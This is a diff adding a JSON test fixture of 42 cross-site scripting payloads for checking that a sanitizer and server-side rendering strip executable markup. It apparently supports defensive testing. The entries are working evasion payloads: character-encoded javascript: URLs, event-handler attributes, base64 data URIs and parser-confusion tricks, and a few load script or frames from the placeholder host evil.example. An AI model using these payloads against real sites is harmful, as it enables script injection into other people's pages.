@@ -1,0 +1,174 @@
+{
+  "$comment": "More XSS payloads (classic evasion forms, encoded and malformed) for the sanitizer and the server-side fill. Every one must render with no executable markup.",
+  "version": 1,
+  "vectors": [
+    {
+      "id": "extra-1",
+      "payload": "<IMG SRC=JaVaScRiPt:alert('XSS')>"
+    },
+    {
+      "id": "extra-2",
+      "payload": "<IMG SRC=&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;&#97;&#108;&#101;&#114;&#116;&#40;&#39;XSS&#39;&#41;>"
+    },
+    {
+      "id": "extra-3",
+      "payload": "<IMG SRC=&#x6A&#x61&#x76&#x61&#x73&#x63&#x72&#x69&#x70&#x74&#x3A&#x61&#x6C&#x65&#x72&#x74&#x28&#x27&#x58&#x53&#x53&#x27&#x29>"
+    },
+    {
+      "id": "extra-4",
+      "payload": "<a href=\"jav&#x09;ascript:alert(1)\">x</a>"
+    },
+    {
+      "id": "extra-5",
+      "payload": "<a href=\"jav&#x0A;ascript:alert(1)\">x</a>"
+    },
+    {
+      "id": "extra-6",
+      "payload": "<a href=\"jav&#x0D;ascript:alert(1)\">x</a>"
+    },
+    {
+      "id": "extra-7",
+      "payload": "<a href=\"&#14;  javascript:alert(1)\">x</a>"
+    },
+    {
+      "id": "extra-8",
+      "payload": "<a href=\"data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==\">x</a>"
+    },
+    {
+      "id": "extra-9",
+      "payload": "<a href=\"//evil.example/x\">x</a>"
+    },
+    {
+      "id": "extra-10",
+      "payload": "<a href=\"%6Aavascript:alert(1)\">x</a>"
+    },
+    {
+      "id": "extra-11",
+      "payload": "<BODY ONLOAD=alert('XSS')>"
+    },
+    {
+      "id": "extra-12",
+      "payload": "<iframe src=\"https://evil.example/frame\"></iframe>"
+    },
+    {
+      "id": "extra-13",
+      "payload": "<script>alert(String.fromCharCode(88,83,83))</script>"
+    },
+    {
+      "id": "extra-14",
+      "payload": "<SCRIPT/XSS SRC=\"http://evil.example/xss.js\"></SCRIPT>"
+    },
+    {
+      "id": "extra-15",
+      "payload": "<SCRIPT/SRC=\"http://evil.example/xss.js\"></SCRIPT>"
+    },
+    {
+      "id": "extra-16",
+      "payload": "<<SCRIPT>alert(\"XSS\");//<</SCRIPT>"
+    },
+    {
+      "id": "extra-17",
+      "payload": "<img src=\"x\" onerror=\"alert(1)\"//>"
+    },
+    {
+      "id": "extra-18",
+      "payload": "<img/src=x/onerror=alert(1)>"
+    },
+    {
+      "id": "extra-19",
+      "payload": "<svg><animate onbegin=alert(1) attributeName=x dur=1s>"
+    },
+    {
+      "id": "extra-20",
+      "payload": "<math><maction actiontype=\"statusline#\" xlink:href=\"javascript:alert(1)\">x</maction></math>"
+    },
+    {
+      "id": "extra-21",
+      "payload": "<form action=\"javascript:alert(1)\"><input type=submit></form>"
+    },
+    {
+      "id": "extra-22",
+      "payload": "<button formaction=\"javascript:alert(1)\">x</button>"
+    },
+    {
+      "id": "extra-23",
+      "payload": "<isindex action=\"javascript:alert(1)\" type=image src=1>"
+    },
+    {
+      "id": "extra-24",
+      "payload": "<video><source onerror=\"alert(1)\"></video>"
+    },
+    {
+      "id": "extra-25",
+      "payload": "<audio src=x onerror=alert(1)>"
+    },
+    {
+      "id": "extra-26",
+      "payload": "<marquee onstart=alert(1)>x</marquee>"
+    },
+    {
+      "id": "extra-27",
+      "payload": "<xmp><p title=\"</xmp><img src=x onerror=alert(1)>\">"
+    },
+    {
+      "id": "extra-28",
+      "payload": "<style>@import 'javascript:alert(1)';</style>"
+    },
+    {
+      "id": "extra-29",
+      "payload": "<div style=\"background:url(javascript:alert(1))\">x</div>"
+    },
+    {
+      "id": "extra-30",
+      "payload": "<link rel=stylesheet href=\"javascript:alert(1)\">"
+    },
+    {
+      "id": "extra-31",
+      "payload": "<meta http-equiv=\"refresh\" content=\"0;url=javascript:alert(1)\">"
+    },
+    {
+      "id": "extra-32",
+      "payload": "<object data=\"data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==\"></object>"
+    },
+    {
+      "id": "extra-33",
+      "payload": "<embed src=\"javascript:alert(1)\">"
+    },
+    {
+      "id": "extra-34",
+      "payload": "<textarea><script>alert(1)</script></textarea>"
+    },
+    {
+      "id": "extra-35",
+      "payload": "<noscript><p title=\"</noscript><img src=x onerror=alert(1)>\">"
+    },
+    {
+      "id": "extra-36",
+      "payload": "<table background=\"javascript:alert(1)\"><tr><td background=\"javascript:alert(2)\">x</td></tr></table>"
+    },
+    {
+      "id": "extra-37",
+      "payload": "<img src=\"http://example.com/a.png\" onerror=x srcset=\"javascript:alert(1)\">"
+    },
+    {
+      "id": "extra-38",
+      "payload": "<svg><use href=\"data:image/svg+xml;base64,PHN2Zz48c2NyaXB0PmFsZXJ0KDEpPC9zY3JpcHQ+PC9zdmc+#x\"></svg>"
+    },
+    {
+      "id": "extra-39",
+      "payload": "<a href=\"javascript&colon;alert(1)\">x</a>"
+    },
+    {
+      "id": "extra-40",
+      "payload": "<a href=\"  &#x6a;avascript:alert(1)\">x</a>"
+    },
+    {
+      "id": "extra-41",
+      "payload": "<p onclick=\"alert(1)\" onmouseover=alert(2)>hover</p>"
+    },
+    {
+      "id": "extra-42",
+      "payload": "<h1 id=\"x\" class=\"y\" style=\"color:red\" onfocus=alert(1) tabindex=0>t</h1>"
+    }
+  ]
+}
